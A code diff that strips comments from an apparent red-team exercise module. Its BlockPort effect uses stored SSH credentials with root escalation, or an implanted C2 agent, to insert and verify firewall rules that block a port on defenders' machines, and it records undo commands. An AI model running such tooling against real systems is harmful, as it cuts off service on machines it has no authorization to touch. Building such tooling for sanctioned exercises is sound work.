@@ -8,7 +8,6 @@ from . import artifactnames as names_mod
 from .base import Effect, Result, can_root, register, root_cmd
 from .takedown import windows_admin
 
-# (mechanism, marker) preference order: the first that HOLDS is what we claim.
 LINUX_MECHANISMS = (("iptables", "i"), ("ufw", "u"), ("nft", "n"))
 WINDOWS_MARKER = "TLALOC_BLOCK"
 
@@ -19,15 +18,11 @@ _MARKERS = re.compile(r"([a-z]+)=(\d+)")
 
 
 def run_root_script(ctx, ip, fh, script, timeout=60):
-    """Multi-command scripts need ONE root shell: `root_cmd` only *prefixes*, so a bare
-    escalation label covers the first command of a `;`-list and nothing after it."""
     return ctx.ssh.ssh(ip, fh["user"], fh.get("password") or "",
                        root_cmd(f"sh -c {shlex.quote(script)}", fh),
                        timeout=timeout, key_path=fh.get("key_path"))
 
 
-# The nft brace spec must stay quoted: unquoted, the `;` inside the braces ends the
-# shell command and the trailing `}` is a syntax error.
 def add_script(port, table, chain):
     return (
         f"iptables -I INPUT -p tcp --dport {port} -j REJECT 2>/dev/null; "
@@ -42,7 +37,6 @@ def add_script(port, table, chain):
 
 
 def verify_script(port, table, chain):
-    """The nft check requires the hook, so a rule in an unhooked chain is not a block."""
     return (
         f"iptables -C INPUT -p tcp --dport {port} -j REJECT >/dev/null 2>&1 "
         f"&& echo vi=1 || echo vi=0; "
@@ -63,13 +57,11 @@ def undo_command(mechanism, port, table):
 
 
 def windows_add(port, rule):
-    """Chosen over New-NetFirewallRule: netsh exists on every SKU under an admin shell."""
     return (f"netsh advfirewall firewall add rule name={rule} dir=in "
             f"action=block protocol=TCP localport={port}")
 
 
 def windows_verify(port, rule):
-    """`netsh show rule` prints the LocalPort and the Action."""
     return (f"$o = netsh advfirewall firewall show rule name={rule} 2>$null; "
             f"if ($o -match '{rule}' -and $o -match 'Block' -and $o -match '{port}') "
             f"{{ '{WINDOWS_MARKER}=ok' }} else {{ '{WINDOWS_MARKER}=no' }}")
@@ -79,9 +71,6 @@ def windows_undo(rule):
     return f"netsh advfirewall firewall delete rule name={rule}"
 
 
-# No check_cmd: reading a rule back needs root (or elevation), and a check failing for
-# the wrong reason marks the artifact DEAD — which switches off every pressure candidate
-# on the box. The restore table and impact ledger carry the block instead.
 def _artifact(ip, detail, paths=None):
     return {"ip": ip, "kind": "impact-block_port", "detail": detail,
             "check_cmd": None, "paths": list(paths or [])}
@@ -179,8 +168,7 @@ class BlockPort(Effect):
         holding = [name for name, marker in LINUX_MECHANISMS
                    if seen.get(f"v{marker}") == "1"]
         if not holding:
-            # Objective not met -> ok=False, but the accepted rule is real: its undo is
-            # recorded (installed=True). A missing `-D` leaves blue blocked after the event.
+            # Objective not met -> ok=False, but the accepted rule is real: its undo is recorded (installed=True). A missing `-D` leaves blue blocked after the event.
             detail = (f"tcp/{port} block did not hold on {ip} — a rule was inserted "
                       f"({inserted}) but no mechanism reports it: "
                       f"{(err or out or '').strip()[:200]}")
@@ -229,12 +217,9 @@ class BlockPort(Effect):
                                           windows_verify(port, rule), timeout=45,
                                           key_path=fh.get("key_path"))
         except TransportError as exc:
-            # The add succeeded, so the rule may already be on the box: a C2 add is a
-            # duplicate (its rc is ignored) and the verify decides.
             return self._windows_via_c2(ctx, ip, port, display, rule,
                                         f"ssh verify: {exc}", rule_may_exist=True)
         if f"{WINDOWS_MARKER}=ok" not in (out or ""):
-            # Not verified: ok=False, but the accepted rule still gets its undo recorded.
             detail = (f"tcp/{port} block did not hold on {ip} — rule {rule} is not "
                       f"reporting Block: {(err or out or '').strip()[:200]}")
             return Result(False, detail,
@@ -259,7 +244,6 @@ class BlockPort(Effect):
                           ip, f"{detail}; unblock: {windows_undo(rule)}")])
 
     def _windows_via_c2(self, ctx, ip, port, display, rule, cause, rule_may_exist=False):
-        """A promoted DC refuses Administrator over SSH; the C2 callback is already there."""
         undo = {"recipe": [f"# block_port on {ip}: undo the rule this activation added",
                            windows_undo(rule)], "secrets": None}
         if ctx.c2 is None:
@@ -270,8 +254,6 @@ class BlockPort(Effect):
         from .implant_channel import box_id_for
         box_id = box_id_for(ctx, ip)
         timeout = int((ctx.cfg.get("c2") or {}).get("task_timeout_sec", 120) or 120)
-        # The Windows agent runs a task as a PowerShell script (no cmd.exe / winexec wrap),
-        # exactly like reestablish's re-arm command.
         try:
             added = ctx.c2.task(box_id, windows_add(port, rule), timeout=timeout)
             verified = ctx.c2.task(box_id, windows_verify(port, rule), timeout=timeout)
